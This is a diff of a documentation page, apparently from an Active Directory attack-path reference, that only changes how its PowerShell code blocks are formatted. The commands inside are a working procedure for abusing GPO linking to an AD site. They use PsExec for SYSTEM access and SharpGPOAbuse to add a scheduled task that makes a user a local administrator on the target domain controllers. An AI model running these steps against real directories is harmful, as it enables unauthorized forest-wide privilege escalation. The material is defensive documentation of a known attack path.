@@ -54,34 +54,34 @@ AD sites are stored in the forest-wide Configuration NC partition, writable by a
 **Step 1: Obtain a SYSTEM session on a DC in the attacker-controlled domain**
 Use PsExec to start a PowerShell terminal as SYSTEM on the DC:
 
-```powershell
+```powershell inline
 PsExec64.exe -s -i -accepteula powershell
 ```
 
 **Step 2: Create a [GPO](/resources/nodes/gpo)**
 Use the GroupPolicy module of RSAT to create the new [GPO](/resources/nodes/gpo):
 
-```powershell
+```powershell inline
 New-GPO -Name "MyGPO"
 ```
 
 **Step 3: Add the compromising setting to the [GPO](/resources/nodes/gpo)**
 Use SharpGPOAbuse to add a scheduled task:
 
-```powershell
+```powershell inline
 .\SharpGPOAbuse.exe --AddComputerTask --TaskName "MyTask" --Author "NT AUTHORITY\SYSTEM" --Command "cmd.exe" --Arguments "/c net localgroup Administrators /Add DUMPSTER\tim" --GPOName "MyGPO"
 ```
 
 **Step 4: Identify a target DC and its site**
 Use the ActiveDirectory module of RSAT to query for DCs in the target domain:
 
-```powershell
+```powershell inline
 Get-ADDomainController -server bastion.local | select Name,Site
 ```
 
 Look up the site DistinguishedName:
 
-```powershell
+```powershell inline
 Get-ADReplicationSite Default-First-Site-Name | select DistinguishedName
 ```
 
@@ -98,7 +98,7 @@ $GPO | Set-GPPermissions -PermissionLevel GpoApply -TargetName "BASTION\\bldc01"
 **Step 6: Link the [GPO](/resources/nodes/gpo) to the site**
 Use the GroupPolicy module of RSAT to link the [GPO](/resources/nodes/gpo) to the site:
 
-```powershell
+```powershell inline
 New-GPLink -Name "MyGPO" -Target "CN=Default-First-Site-Name,CN=Sites,CN=Configuration,DC=bastion,DC=local" -Server dc01.dumpster.fire
 ```
 
